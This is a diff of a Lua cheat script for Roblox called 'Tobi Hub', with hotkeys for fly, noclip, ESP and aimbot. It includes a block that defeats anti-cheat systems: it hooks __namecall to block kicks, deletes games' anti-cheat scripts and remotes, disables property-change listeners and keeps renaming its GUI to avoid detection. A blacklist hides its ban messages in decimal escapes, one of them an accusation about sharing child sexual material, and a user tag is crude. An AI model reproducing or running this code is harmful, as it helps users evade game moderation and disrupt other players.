+	["Custom9"] = {
+		Tag = "NO BITCHES?",
+		Color = Color3.fromRGB(176, 0, 0),
+		SCHAT = "NO BITCHES?"
+	},
+}
+
+function loaddefaults()
+	text2 = false
+	hotkeyopen = 'q'
+	hotkeyfocus = ';'
+	hotkeyfly = ''
+	hotkeyxray = ''
+	hotkeyesp = ''
+	hotkeyaimbot = ''
+	prefix = '.'
+	prompt = 'Tobi Hub Prompt >'
+	enterCMD = {}
+	gotoPos = 0
+	gotoPosSide = 0
+	gotoPosHead = 0
+	WPs = {}
+	discordTag = ''
+	permfcspeed = 1
+	permflyspeed = 1
+	permwalkspeed = 50
+	permjumppower = 150
+	permhipheight = 20
+	permgravity = 196.2
+	permmaxsl = 89.99
+	Adm = {}
+	hkBinds = {}
+	dStyle = "rounded"
+	conFly = true
+	suggestions = true
+	oldNum = 0
+	hotkeyctp = "LeftControl"
+	permspamspeed = 1
+	mentions = true
+	sDetect = true
+	SavedPos = {X = 900, Y = 600}
+	hotkeynoclip = ""
+	ChatBind = false
+	CMDTab = {"commands","credits","plugin","changestyle","hotkeys","entercmds","support","",""}
+	TabsOff = true
+	KeepCMDXOn = false
+	ifKickedAuto = false
+	whyIs = 0
+	combos = {}
+	drawingtype = "old"
+	aliases = {}
+	clicktplimit = 0
+end
+
+function updatesaves()
+	local update = {
+		text2 = text2;
+		hotkeyopen = hotkeyopen;
+		hotkeyfocus = hotkeyfocus;
+		hotkeyfly = hotkeyfly;
+		hotkeyxray = hotkeyxray;
+		hotkeyesp = hotkeyesp;
+		hotkeyaimbot = hotkeyaimbot;
+		prefix = prefix;
+		prompt = prompt;
+		enterCMD = enterCMD;
+		gotoPos = gotoPos;
+		gotoPosSide = gotoPosSide;
+		gotoPosHead = gotoPosHead;
+		WPs = WPs;
+		discordTag = discordTag;
+		permfcspeed = permfcspeed;
+		permflyspeed = permflyspeed;
+		permwalkspeed = permwalkspeed;
+		permjumppower = permjumppower;
+		permhipheight = permhipheight;
+		permgravity = permgravity;
+		permmaxsl = permmaxsl;
+		Adm = Adm;
+		AdmIG = AdmIG;
+		hkBinds = hkBinds;
+		dStyle = dStyle;
+		conFly = conFly;
+		suggestions = suggestions;
+		oldNum = oldNum;
+		hotkeyctp = hotkeyctp;
+		permspamspeed = permspamspeed;
+		mentions = mentions;
+		sDetect = sDetect;
+		SavedPos = SavedPos;
+		hotkeynoclip = hotkeynoclip;
+		ChatBind = ChatBind;
+		CMDTab = CMDTab;
+		TabsOff = TabsOff;
+		KeepCMDXOn = KeepCMDXOn;
+		ifKickedAuto = ifKickedAuto;
+		whyIs = whyIs;
+		drawingtype = drawingtype;
+		aliases = aliases;
+		clicktplimit = clicktplimit;
+		combos = combos;
+	}
+	writefile("Tobi-Hub.lua", game:GetService("HttpService"):JSONEncode(update))
+end
+
+function loadsaves()
+	local success, errorsend = pcall(function()
+		saves = game:GetService("HttpService"):JSONDecode(readfile("Tobi-Hub.lua"))
+	end)
+	if not success then
+		loaddefaults()
+		updatesaves()
+		return
+	end
+	text2 = saves.text2
+	hotkeyopen = saves.hotkeyopen
+	hotkeyfocus = saves.hotkeyfocus
+	hotkeyfly = saves.hotkeyfly
+	hotkeyxray = saves.hotkeyxray
+	hotkeyesp = saves.hotkeyesp
+	hotkeyaimbot = saves.hotkeyaimbot
+	prefix = saves.prefix
+	prompt = saves.prompt
+	enterCMD = saves.enterCMD
+	gotoPos = saves.gotoPos
+	gotoPosSide = saves.gotoPosSide
+	gotoPosHead = saves.gotoPosHead
+	WPs = saves.WPs
+	discordTag = saves.discordTag
+	permfcspeed = saves.permfcspeed
+	permflyspeed = saves.permflyspeed
+	permwalkspeed = saves.permwalkspeed
+	permjumppower = saves.permjumppower
+	permhipheight = saves.permhipheight
+	permgravity = saves.permgravity
+	permmaxsl = saves.permmaxsl
+	Adm = saves.Adm
+	AdmIG = saves.AdmIG
+	hkBinds = saves.hkBinds
+	dStyle = saves.dStyle
+	conFly = saves.conFly
+	suggestions = saves.suggestions
+	oldNum = saves.oldNum
+	hotkeyctp = saves.hotkeyctp
+	permspamspeed = saves.permspamspeed
+	mentions = saves.mentions
+	sDetect = saves.sDetect
+	SavedPos = saves.SavedPos
+	hotkeynoclip = saves.hotkeynoclip
+	ChatBind = saves.ChatBind
+	CMDTab = saves.CMDTab
+	TabsOff = saves.TabsOff
+	KeepCMDXOn = saves.KeepCMDXOn
+	ifKickedAuto = saves.ifKickedAuto
+	whyIs = saves.whyIs
+	combos = saves.combos
+	drawingtype = saves.drawingtype
+	aliases = saves.aliases
+	clicktplimit = saves.clicktplimit
+end
+
+if writefile and readfile then
+	loadsaves()
+else
+	loaddefaults()
+end
+
+checkArg = {
+	[172667278.9] = "\85\115\105\110\103\32\98\111\116\115\32\116\111\32\39\97\116\116\101\109\112\116\39\32\116\111\32\114\97\105\100\32\67\77\68\45\88\32\115\101\114\118\101\114\46",
+	[117849776.6] = "\83\116\105\108\108\32\110\101\101\100\32\116\104\97\116\32\114\101\97\115\111\110\32\111\110\32\119\104\121\46",
+	[838753790.5] = "\100\117\110\110\111\32\119\104\121\32\121\111\117\114\32\98\108\39\101\100\32\98\117\116\32\103\111\110\110\97\32\107\101\101\112\32\117\32\115\105\110\99\101\32\117\114\32\112\114\111\102\105\108\101\32\103\97\121\46",
+	[3993039278.4] = "",
+	[628686490.5] = "\83\101\110\100\105\110\103\32\99\104\105\108\100\112\111\114\110\32\116\111\32\104\122\46",
+	[303591427.1] = "",
+	[6571024505.1] = "\110\105\99\101\32\116\114\121",
+	[54603839] = "",
+}
+local requirements = cmdlp["\85\115\101\114\73\100"]
+
+function isDoneLoading(arg)
+	if checkArg[requirements * 290 / 100] then
+		whyIs = requirements
+		updatesaves()
+		return false
+	elseif checkArg[whyIs * 290 / 100] then
+		return false
+	else
+		whyIs = 0
+		updatesaves()
+		return true
+	end
+end
+
+if cmduis.VREnabled then
+	SavedPos = {X = 147, Y = 324}
+end
+
+function commandsLoaded()
+	return isDoneLoading()
+end
+
+Inputting = false
+ChatBar = nil
+Current = nil
+
+if not commandsLoaded() then
+	Stand("\89\111\117\32\97\114\101\32\110\111\116\32\119\101\108\99\111\109\101\32\97\116\32\67\77\68\45\88\46","\67\77\68\45\88\32\119\105\108\108\32\110\111\116\32\114\117\110\46","","\82\101\97\115\111\110\58\32"..checkArg[whyIs * 290 / 100],"","",false)
+	repeat wait() until RunDude == true
+end
+
+function Check()
+	wait(.1)
+	Inputting = false
+	Disconnection:Disconnect()
+end
+
+function InputBegan()
+	if cmduis:GetFocusedTextBox() then
+		ChatBar = cmduis:GetFocusedTextBox()
+		Inputting = true
+		Current = ChatBar.FocusLost
+		Disconnection = Current:Connect(Check)
+	end
+end
+InputConnect = cmduis.InputBegan:Connect(InputBegan)
+
+AntiCheat = {
+	ScriptDetectOff = false;
+	TurboNameSpam = false;
+	HideParentInExploit = false;
+	HideParentInPG = false;
+	AutoAntiKick = false;
+	RemoveScripts = false;
+	IntroAudioOff = false;
+	DontJumbleNames = false;
+	OneTimeScramble = false;
+	PrintingOff = false;
+	NoGui = false;
+	Custom1 = false;
+	Attachment = "HairAttachment";
+	Warning1 = false;
+	CheckFocusBreak = false;
+}
+
+AntiCheat.Games = {
+	
+	[176053469] = function()
+		AntiCheat.CheckFocusBreak = true
+		Unnamed.Parent = Parents[3]
+	end,
+	
+	[4052062489] = function()
+		AntiCheat.AutoAntiKick = true
+	end,
+	
+	[5278850819] = function()
+		workspace.FallenPartsDestroyHeight = 0/0
+		AntiCheat.Attachment = "Sf"
+		AntiCheat.Warning1 = true
+		for _,v in pairs(workspace.Structure.KillPart:GetChildren()) do
+			v:Destroy()
+		end
+		for _,v in pairs(workspace.Structure.Edges:GetChildren()) do
+			v:Destroy()
+		end
+		for _,c in pairs(getconnections(char.DescendantAdded)) do c:Disable() end
+		for _,c in pairs(getconnections(hrp:GetPropertyChangedSignal("Velocity"))) do c:Disable() end
+		for _,c in pairs(getconnections(hum:GetPropertyChangedSignal("WalkSpeed"))) do c:Disable() end
+		for _,c in pairs(getconnections(hum:GetPropertyChangedSignal("JumpPower"))) do c:Disable() end
+		for _,c in pairs(getconnections(game.ReplicatedStorage.Remotes.ChildRemoved)) do c:Disable() end
+		game.ReplicatedStorage.Remotes.event:Destroy()
+	end,
+
+	[2988554876] = function()
+		cmdrs.AC:Destroy()
+		cmdlp.PlayerScripts.AntiCheat:Destroy()
+	end,
+
+    [10019007167] = function()
+        AntiCheat.ScriptDetectOff = true
+        AntiCheat.IntroAudioOff = true
+		Unnamed.Parent = Parents[3]
+    end,
+}
+
+if AntiCheat.Games[game.PlaceId] then
+	pcall(function() AntiCheat.Games[game.PlaceId]() end)
+end
+
+if AntiCheat.Custom1 then
+	local old = mt.__namecall
+	setreadonly(mt, false)
+	mt.__namecall = newcclosure(function(self,...)
+		if self.Name == "TimeEvent" then
+			return
+		end
+		return old(self, ...)
+	end)
+	setreadonly(mt, true)
+end
+
+if AntiCheat.HideParentInPG then
+	getParent = cmdlp.PlayerGui
+end
+
+if AntiCheat.HideParentInExploit then
+	if syn.protect_gui then
+		getParent = syn.protect_gui
+		syn.protect_gui(Unnamed)
+	elseif get_hidden_gui then
+		getParet = get_hidden_gui
+		Unnamed.Parent = get_hidden_gui()
+	else
+		Stand("Your exploit does not support syn.protect_gui/get_hidden_gui!","Tobi Hub cannot run.","Explanation;","This game has an anti-cheat and our way of stopping it is through syn.protect_gui/get_hidden_gui.","","Run Anyway",true)
+		repeat wait() until RunDude == true
+	end
+end
+
+if AntiCheat.AutoAntiKick then
+	local oldcall = mt.__namecall
+	setreadonly(mt,false)
+	mt.__namecall = newcclosure(function(...)
+		local args = {...}
+		if getnamecallmethod() == "Kick" then
+			return nil
+		end
+		return oldcall(self,...)
+	end)
+end
+
+if AntiCheat.RemoveScripts then
+	for _,v in pairs(cmdp:GetDescendants()) do
+		if v:IsA("LocalScript") and v.Name ~= "Animate" and v.Parent ~= "Chat" then
+			v:Destroy()
+		end
+	end
+	Stand("Tobi Hub has to delete local scripts!","Your game may not work.","Explanation;","This game has an anticheat and our way of solving it is removing scripts.","","Run Anyway",true)
+	repeat wait() until RunDude == true
+end
+
+if AntiCheat.OneTimeScramble then
+	Unnamed.Name = math.random(1,100000)
+end
+
+local AudioIds = {5032588119}
+
+if AntiCheat.IntroAudioOff == false then
+	local Sound2 = Instance.new("Sound", nil)
+	local c = getconnections(game:GetService("PolicyService").ChildAdded)
+	for i,v in pairs(c) do v:Disable() end
+	Sound2.Parent = game:GetService("PolicyService")
+	for i,v in pairs(c) do v:Enable() end
+	Sound2.Name = "19324854"
+	Sound2.SoundId = "http://www.roblox.com/asset/?id="..AudioIds[1]
+	Sound2:Play()
+end
+
+holder = Instance.new("Frame", getParent)
+holder.Visible = false
+output = Instance.new("Frame", getParent)
+output1 = Instance.new("TextLabel", getParent)
+output2 = Instance.new("TextLabel", getParent)
+output3 = Instance.new("TextLabel", getParent)
+output4 = Instance.new("TextLabel", getParent)
+output5 = Instance.new("TextLabel", getParent)
+output6 = Instance.new("TextLabel", getParent)
+output7 = Instance.new("TextLabel", getParent)
+output8 = Instance.new("TextLabel", getParent)
+output9 = Instance.new("TextLabel", getParent)
+entry = Instance.new("Frame", getParent)
+user = Instance.new("TextLabel", getParent)
+cmd = Instance.new("TextBox", getParent)
+cmdsu = Instance.new("TextLabel", getParent)
+output.Name = "output"
+output.Parent = holder
+output.BackgroundColor3 = Color3.new(0.117647, 0.117647, 0.117647)
+output.BorderSizePixel = 0
+output.Position = UDim2.new(0, -8, 0, 19)
+output.Size = UDim2.new(0, 525, 0, 253)
+output.Style = Enum.FrameStyle.RobloxRound
+output.Visible = false
+
+local Gui = {}
+if not AntiCheat.HideParentInExploit and getParent ~= game then
+	for _,v in pairs(getParent:GetDescendants()) do
+		table.insert(Gui,v.Name)
+		table.insert(Gui,math.random(-2e9,2e9))
+	end
+end
+
+if getParent ~= game then
+	game:GetService("RunService").RenderStepped:Connect(function()
+		if AntiCheat.DontJumbleNames == false then
+			if AntiCheat.HideParentInExploit == false then
+				if AntiCheat.TurboNameSpam == false then
+					Unnamed.Name = Gui[math.random(#Gui)]
+				else
+					for _,v in pairs(Unnamed:GetDescendants()) do
+						v.Name = Gui[math.random(#Gui)]
+					end
+				end
+			else
+				if AntiCheat.TurboNameSpam == false then
+					Unnamed.Name = math.random(1000000)
+				else
+					for _,v in pairs(Unnamed:GetDescendants()) do
+						v.Name = math.random(1000000)
+					end
+				end
+			end
+		end
+	end)
+end
+
+function Confirm(Reason,Reason2)
+	Confirmation = false
+	HeyDestroyed = false
+
+	ConfirmationFrame = Instance.new("Frame", getParent)
+	Sure = Instance.new("TextLabel", getParent)
+	Not = Instance.new("TextLabel", getParent)
+	Help2 = Instance.new("TextLabel", getParent)
+	Yes = Instance.new("TextButton", getParent)
+	No = Instance.new("TextButton", getParent)
+
+	ConfirmationFrame.Name = "ConfirmationFrame"
+	ConfirmationFrame.Parent = Unnamed
+	ConfirmationFrame.BackgroundColor3 = Color3.new(0.117647, 0.117647, 0.117647)
+	ConfirmationFrame.BackgroundTransparency = 0
+	ConfirmationFrame.BorderSizePixel = 0
+	ConfirmationFrame.Position = UDim2.new(0.328281224, 0, 0.362222254, 0)
+	ConfirmationFrame.Size = UDim2.new(0.342812598, 0, 0.275277853, 0)
+
+	Sure.Name = "Sure"
+	Sure.Parent = ConfirmationFrame
+	Sure.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	Sure.BackgroundTransparency = 1.000
+	Sure.Position = UDim2.new(0.489562482, 0, 0.113113157, 0)
+	Sure.Size = UDim2.new(0.0199999996, 0, 0.0500000007, 0)
+	Sure.Font = Enum.Font.GothamBold
+	Sure.Text = Reason
+	Sure.TextColor3 = Color3.fromRGB(255, 255, 255)
+	Sure.TextSize = 20.000
+
+	Not.Name = "Not"
+	Not.Parent = ConfirmationFrame
+	Not.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	Not.BackgroundTransparency = 1.000
+	Not.Position = UDim2.new(0.459936291, 0, 0.222500637, 0)
+	Not.Size = UDim2.new(0.0692250952, 0, 0.10650862, 0)
+	Not.Font = Enum.Font.GothamBold
+	Not.Text = Reason2
+	Not.TextColor3 = Color3.fromRGB(255, 255, 255)
+	Not.TextSize = 20.000
+
+	if Reason == "Default" then
+		Sure.Text = "Are you sure you want to run this command?"
+	end
+	if Reason2 == "Default" then
+		Not.Text = "This may not work properly."
+	end
+
+	Help2.Name = "Help2"
+	Help2.Parent = ConfirmationFrame
+	Help2.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	Help2.BackgroundTransparency = 1.000
+	Help2.Position = UDim2.new(0.467900336, 0, 0.834136486, 0)
+	Help2.Size = UDim2.new(0.0622250475, 0, 0.118617564, 0)
+	Help2.Font = Enum.Font.GothamBold
+	Help2.Text = "Need help? "..cordCode
+	Help2.TextColor3 = Color3.fromRGB(255, 255, 255)
+	Help2.TextSize = 20.000
+
+	Yes.Name = "Yes"
+	Yes.Parent = ConfirmationFrame
+	Yes.BackgroundColor3 = Color3.fromRGB(93, 93, 93)
+	Yes.BackgroundTransparency = 0.700
+	Yes.BorderColor3 = Color3.fromRGB(53, 51, 51)
+	Yes.BorderSizePixel = 0
+	Yes.Position = UDim2.new(0.310771585, 0, 0.50248313, 0)
+	Yes.Size = UDim2.new(0.155925438, 0, 0.147881001, 0)
+	Yes.Font = Enum.Font.GothamBold
+	Yes.Text = "Yes"
+	Yes.TextColor3 = Color3.fromRGB(255, 255, 255)
+	Yes.TextSize = 30.000
+	Yes.MouseButton1Down:Connect(function()
+		ConfirmationFrame:Destroy()
+		Confirmation = true
+		HeyDestroyed = true
+	end)
+
+	No.Name = "No"
+	No.Parent = ConfirmationFrame
+	No.BackgroundColor3 = Color3.fromRGB(93, 93, 93)
+	No.BackgroundTransparency = 0.700
+	No.BorderColor3 = Color3.fromRGB(53, 51, 51)
+	No.BorderSizePixel = 0
+	No.Position = UDim2.new(0.545502543, 0, 0.50248313, 0)
+	No.Size = UDim2.new(0.155925438, 0, 0.147881001, 0)
+	No.Font = Enum.Font.GothamBold
+	No.Text = "No"
+	No.TextColor3 = Color3.fromRGB(255, 255, 255)
+	No.TextSize = 30.000
+	No.MouseButton1Down:Connect(function()
+		ConfirmationFrame:Destroy()
+		Confirmation = false
+		HeyDestroyed = true
+	end)
+
+	repeat wait(.01) until HeyDestroyed == true
+end
+
+holder.Name = "holder"
+holder.Parent = Unnamed
+holder.ZIndex = 2147483647
+holder.BackgroundColor3 = Color3.new(1, 1, 1)
+holder.BackgroundTransparency = 1
+holder.Position = UDim2.new(0, SavedPos.X, 0, SavedPos.Y)
+holder.Size = UDim2.new(0, 525, 0, 277)
+holder.Active = false
+
+local updatedebounce = tick()
+holder.Changed:Connect(function()
+	if tick() - updatedebounce > 2 then
+		SavedPos = {X = holder.AbsolutePosition.X, Y = holder.AbsolutePosition.Y}
+		updatesaves()
+		updatedebounce = tick()
+	end
+end)
+
+HoldTab = Instance.new("Frame",getParent)
+TnOT = Instance.new("TextLabel",getParent)
+Splitz = Instance.new("Frame",getParent)
+T1 = Instance.new("TextLabel",getParent)
+XE = Instance.new("TextButton",getParent)
+T2 = Instance.new("TextLabel",getParent)
+XE_2 = Instance.new("TextButton",getParent)
+T4 = Instance.new("TextLabel",getParent)
+XE_3 = Instance.new("TextButton",getParent)
+T3 = Instance.new("TextLabel",getParent)
+XE_4 = Instance.new("TextButton",getParent)
+T8 = Instance.new("TextLabel",getParent)
+XE_5 = Instance.new("TextButton",getParent)
+T6 = Instance.new("TextLabel",getParent)
+XE_6 = Instance.new("TextButton",getParent)
+T5 = Instance.new("TextLabel",getParent)
+XE_7 = Instance.new("TextButton",getParent)
+T7 = Instance.new("TextLabel",getParent)
+XE_8 = Instance.new("TextButton",getParent)
+T9 = Instance.new("TextLabel",getParent)
+XE_9 = Instance.new("TextButton",getParent)
+
+HoldTab.Name = "HoldTab"
+HoldTab.Parent = Unnamed
+HoldTab.Active = true
+createDrag(HoldTab)
+HoldTab.BackgroundColor3 = Color3.new(0.219608, 0.219608, 0.219608)
+HoldTab.BorderSizePixel = 0
+HoldTab.Position = UDim2.new(0.745833397, 0, 0.518735349, 0)
+HoldTab.Size = UDim2.new(0, 148, 0, 306)
+
+if TabsOff then HoldTab.Visible = false end
+
+TnOT.Name = "TnOT"
+TnOT.Parent = HoldTab
+TnOT.BackgroundColor3 = Color3.new(1, 1, 1)
+TnOT.BackgroundTransparency = 1
+TnOT.BorderSizePixel = 0
+TnOT.Position = UDim2.new(-0.00416688668, 0, -0.000872443721, 0)
+TnOT.Size = UDim2.new(0, 148, 0, 23)
+TnOT.Font = Enum.Font.GothamBold
+TnOT.Text = "CMD TABS"
+TnOT.TextColor3 = Color3.new(1, 1, 1)
+TnOT.TextSize = 20
+
+Splitz.Name = "Splitz"
+Splitz.Parent = HoldTab
+Splitz.BackgroundColor3 = Color3.new(1, 1, 1)
+Splitz.BorderSizePixel = 0
+Splitz.Position = UDim2.new(-0.00416660309, 0, 0.074290961, 0)
+Splitz.Size = UDim2.new(0, 148, 0, 1)
+
+entry.Name = "entry"
+entry.Parent = holder
+entry.BackgroundColor3 = Color3.new(0.117647, 0.117647, 0.117647)
+entry.BorderSizePixel = 0
+entry.Position = UDim2.new(-0.0152380951, 0, 0.965582669, 0)
+entry.Size = UDim2.new(0, 525, 0, 38)
+ 
+user.Name = "user"
+user.Parent = entry
+user.BackgroundColor3 = Color3.new(1, 1, 1)
+user.BackgroundTransparency = 1
+user.Position = UDim2.new(-0.0152380941, 0, 0, 0)
+user.Size = UDim2.new(0, 137, 0, 36)
+user.Font = Enum.Font.Code
+user.Text = prompt
+user.TextColor3 = Color3.new(1, 0.333333, 0)
+user.TextSize = 16
+user.TextXAlignment = Enum.TextXAlignment.Right
+ 
+cmd.Name = "cmd"
+cmd.Parent = cmdsu
+cmd.BackgroundColor3 = Color3.new(1, 1, 1)
+cmd.BackgroundTransparency = 1
+cmd.BorderSizePixel = 0
+cmd.Position = UDim2.new(-0, 0, 0, 0)
+cmd.Size = UDim2.new(0, 341, 0, 35)
+cmd.Font = Enum.Font.Code
+cmd.PlaceholderText = "Enter CMD here"
+cmd.Text = ""
+cmd.TextWrapped = true
+cmd.TextColor3 = Color3.fromRGB(255,255,255)
+cmd.PlaceholderColor3 = Color3.fromRGB(255,255,255)
+cmd.TextSize = 14
+cmd.TextXAlignment = Enum.TextXAlignment.Left
+cmd.ClearTextOnFocus = false
+
+cmdsu.Name = "cmdsu"
+cmdsu.Parent = entry
+cmdsu.BackgroundColor3 = Color3.new(1, 1, 1)
+cmdsu.BackgroundTransparency = 1
+cmdsu.BorderSizePixel = 0
+cmdsu.Position = UDim2.new(0.274285644, 0, 0, 0)
+cmdsu.Size = UDim2.new(0, 341, 0, 35)
+cmdsu.Font = Enum.Font.Code
+cmdsu.Text = ""
+cmdsu.TextWrapped = true
+cmdsu.TextColor3 = Color3.fromRGB(100,100,100)
+cmdsu.TextSize = 14
+cmdsu.TextXAlignment = Enum.TextXAlignment.Left
+
+output1.Name = "output1"
+output1.Parent = output
+output1.BackgroundColor3 = Color3.new(1, 1, 1)
+output1.BackgroundTransparency = 1
+output1.Position = UDim2.new(0.0157605428, 0, 0.849240005, 0)
+output1.Size = UDim2.new(0, 500, 0, 27)
+output1.Font = Enum.Font.Code
+output1.Text = "Need help? "..cordCode
+output1.TextColor3 = Color3.new(0.698039, 0.698039, 0.698039)
+output1.TextSize = 16
+output1.TextXAlignment = Enum.TextXAlignment.Left
+output1.TextWrapped = true
+output1.TextTruncate = Enum.TextTruncate.AtEnd
+
+output2.Name = "output2"
+output2.Parent = output
+output2.BackgroundColor3 = Color3.new(1, 1, 1)
+output2.BackgroundTransparency = 1
+output2.Position = UDim2.new(0.0157605428, 0, 0.74252063, 0)
+output2.Size = UDim2.new(0, 500, 0, 27)
+output2.Font = Enum.Font.Code
+output2.Text = "Current version: "..ver
+output2.TextColor3 = Color3.new(0.698039, 0.698039, 0.698039)
+output2.TextSize = 16
+output2.TextXAlignment = Enum.TextXAlignment.Left
+output2.TextWrapped = true
+output2.TextTruncate = Enum.TextTruncate.AtEnd
+ 
+output3.Name = "output3"
+output3.Parent = output
+output3.BackgroundColor3 = Color3.new(1, 1, 1)
+output3.BackgroundTransparency = 1
+output3.Position = UDim2.new(0.0157605428, 0, 0.639753819, 0)
+output3.Size = UDim2.new(0, 500, 0, 27)
+output3.Font = Enum.Font.Code
+output3.Text = "Made by "..DevCords[1].." & pigeon"
+output3.TextColor3 = Color3.new(0.698039, 0.698039, 0.698039)
+output3.TextSize = 16
+output3.TextXAlignment = Enum.TextXAlignment.Left
+output3.TextWrapped = true
+output3.TextTruncate = Enum.TextTruncate.AtEnd
+ 
+output4.Name = "output4"
+output4.Parent = output
+output4.BackgroundColor3 = Color3.new(1, 1, 1)
+output4.BackgroundTransparency = 1
+output4.Position = UDim2.new(0.0157605428, 0, 0.533034444, 0)
+output4.Size = UDim2.new(0, 500, 0, 27)
+output4.Font = Enum.Font.Code
+output4.TextColor3 = Color3.new(0.698039, 0.698039, 0.698039)
+output4.TextSize = 16
+output4.TextXAlignment = Enum.TextXAlignment.Left
+output4.TextWrapped = true
+output4.TextTruncate = Enum.TextTruncate.AtEnd
+local Hints = {"Did you know you can execute multiple commands with ';;'?","Did you know you can create a wait using timedcmd in loops?","You can find commands using 'cmds'.","You can change your prefix by doing 'prefixnew (key)'","Did you know Tobi Hub was created in October 2019?"}
+output4.Text = Hints[math.random(1,#Hints)]
+
+output5.Name = "output5"
+output5.Parent = output
+output5.BackgroundColor3 = Color3.new(1, 1, 1)
+output5.BackgroundTransparency = 1
+output5.Position = UDim2.new(0.0157605428, 0, 0.430267632, 0)
+output5.Size = UDim2.new(0, 500, 0, 27)
+output5.Font = Enum.Font.Code
+output5.Text = ""
+output5.TextColor3 = Color3.new(0.698039, 0.698039, 0.698039)
+output5.TextSize = 16
+output5.TextXAlignment = Enum.TextXAlignment.Left
+output5.TextWrapped = true
+output5.TextTruncate = Enum.TextTruncate.AtEnd
+ 
+output6.Name = "output6"
+output6.Parent = output
+output6.BackgroundColor3 = Color3.new(1, 1, 1)
+output6.BackgroundTransparency = 1
+output6.Position = UDim2.new(0.0157605428, 0, 0.323548257, 0)
+output6.Size = UDim2.new(0, 500, 0, 27)
+output6.Font = Enum.Font.Code
+output6.Text = ""
+output6.TextColor3 = Color3.new(0.698039, 0.698039, 0.698039)
+output6.TextSize = 16
+output6.TextXAlignment = Enum.TextXAlignment.Left
+output6.TextWrapped = true
+output6.TextTruncate = Enum.TextTruncate.AtEnd
+ 
+output7.Name = "output7"
+output7.Parent = output
+output7.BackgroundColor3 = Color3.new(1, 1, 1)
+output7.BackgroundTransparency = 1
+output7.Position = UDim2.new(0.0157605428, 0, 0.22078146, 0)
+output7.Size = UDim2.new(0, 500, 0, 27)
+output7.Font = Enum.Font.Code
+output7.Text = ""
+output7.TextColor3 = Color3.new(0.698039, 0.698039, 0.698039)
+output7.TextSize = 16
+output7.TextXAlignment = Enum.TextXAlignment.Left
+output7.TextWrapped = true
+output7.TextTruncate = Enum.TextTruncate.AtEnd
+ 
+output8.Name = "output8"
+output8.Parent = output
+output8.BackgroundColor3 = Color3.new(1, 1, 1)
+output8.BackgroundTransparency = 1
+output8.Position = UDim2.new(0.0157605428, 0, 0.114062086, 0)
+output8.Size = UDim2.new(0, 500, 0, 27)
+output8.Font = Enum.Font.Code
+output8.Text = ""
+output8.TextColor3 = Color3.new(0.698039, 0.698039, 0.698039)
+output8.TextSize = 16
+output8.TextXAlignment = Enum.TextXAlignment.Left
+output8.TextWrapped = true
+output8.TextTruncate = Enum.TextTruncate.AtEnd
+ 
+output9.Name = "output9"
+output9.Parent = output
+output9.BackgroundColor3 = Color3.new(1, 1, 1)
+output9.BackgroundTransparency = 1
+output9.Position = UDim2.new(0.0157605428, 0, 0.0112952888, 0)
+output9.Size = UDim2.new(0, 500, 0, 27)
+output9.Font = Enum.Font.Code
+output9.Text = ""
+output9.TextColor3 = Color3.new(0.698039, 0.698039, 0.698039)
+output9.TextSize = 16
+output9.TextXAlignment = Enum.TextXAlignment.Left
+output9.TextWrapped = true
+output9.TextTruncate = Enum.TextTruncate.AtEnd
+
+function sFLY(vfly)
+	FLYING = false
+	speedofthefly = 1
+	speedofthevfly = 1
+	while not cmdlp or not cmdlp.Character or not cmdlp.Character:FindFirstChild('HumanoidRootPart') or not cmdlp.Character:FindFirstChild('Humanoid') or not cmdm do
+		 wait()
+	end 
+	local T = cmdlp.Character.HumanoidRootPart
+	local CONTROL = {F = 0, B = 0, L = 0, R = 0, Q = 0, E = 0}
+	local lCONTROL = {F = 0, B = 0, L = 0, R = 0, Q = 0, E = 0}
+	local SPEED = 0
+	local function FLY()
+		FLYING = true
+		local BG = Instance.new('BodyGyro', T)
+		local BV = Instance.new('BodyVelocity', T)
+		BG.P = 9e4
+		BG.maxTorque = Vector3.new(9e9, 9e9, 9e9)
+		BG.cframe = T.CFrame
+		BV.velocity = Vector3.new(0, 0, 0)
+		BV.maxForce = Vector3.new(9e9, 9e9, 9e9)
+		spawn(function()
+			while FLYING do
+				if not vfly then
+					cmdlp.Character:FindFirstChild("Humanoid").PlatformStand = true
+				end
+				if CONTROL.L + CONTROL.R ~= 0 or CONTROL.F + CONTROL.B ~= 0 or CONTROL.Q + CONTROL.E ~= 0 then
+					SPEED = 50
+				elseif not (CONTROL.L + CONTROL.R ~= 0 or CONTROL.F + CONTROL.B ~= 0 or CONTROL.Q + CONTROL.E ~= 0) and SPEED ~= 0 then
+					SPEED = 0
+				end
+				if (CONTROL.L + CONTROL.R) ~= 0 or (CONTROL.F + CONTROL.B) ~= 0 or (CONTROL.Q + CONTROL.E) ~= 0 then
+					BV.velocity = ((workspace.CurrentCamera.CoordinateFrame.lookVector * (CONTROL.F + CONTROL.B)) + ((workspace.CurrentCamera.CoordinateFrame * CFrame.new(CONTROL.L + CONTROL.R, (CONTROL.F + CONTROL.B + CONTROL.Q + CONTROL.E) * 0.2, 0).p) - workspace.CurrentCamera.CoordinateFrame.p)) * SPEED
+					lCONTROL = {F = CONTROL.F, B = CONTROL.B, L = CONTROL.L, R = CONTROL.R}
+				elseif (CONTROL.L + CONTROL.R) == 0 and (CONTROL.F + CONTROL.B) == 0 and (CONTROL.Q + CONTROL.E) == 0 and SPEED ~= 0 then
+					BV.velocity = ((workspace.CurrentCamera.CoordinateFrame.lookVector * (lCONTROL.F + lCONTROL.B)) + ((workspace.CurrentCamera.CoordinateFrame * CFrame.new(lCONTROL.L + lCONTROL.R, (lCONTROL.F + lCONTROL.B + CONTROL.Q + CONTROL.E) * 0.2, 0).p) - workspace.CurrentCamera.CoordinateFrame.p)) * SPEED
+				else
+					BV.velocity = Vector3.new(0, 0, 0)
+				end
+				BG.cframe = workspace.CurrentCamera.CoordinateFrame
+				wait()
+			end
+			CONTROL = {F = 0, B = 0, L = 0, R = 0, Q = 0, E = 0}
+			lCONTROL = {F = 0, B = 0, L = 0, R = 0, Q = 0, E = 0}
+			SPEED = 0
+			BG:destroy()
+			BV:destroy()
+			cmdlp.Character.Humanoid.PlatformStand = false
+		end)
+	end
+	cmdm.KeyDown:connect(function(KEY)
+		if KEY:lower() == 'w' then
+			if vfly then
+				CONTROL.F = speedofthevfly
+			else
+				CONTROL.F = speedofthefly
+			end
+		elseif KEY:lower() == 's' then
+			if vfly then
+				CONTROL.B = - speedofthevfly
+			else
+				CONTROL.B = - speedofthefly
+			end
+		elseif KEY:lower() == 'a' then
+			if vfly then
+				CONTROL.L = - speedofthevfly
+			else
+				CONTROL.L = - speedofthefly
+			end
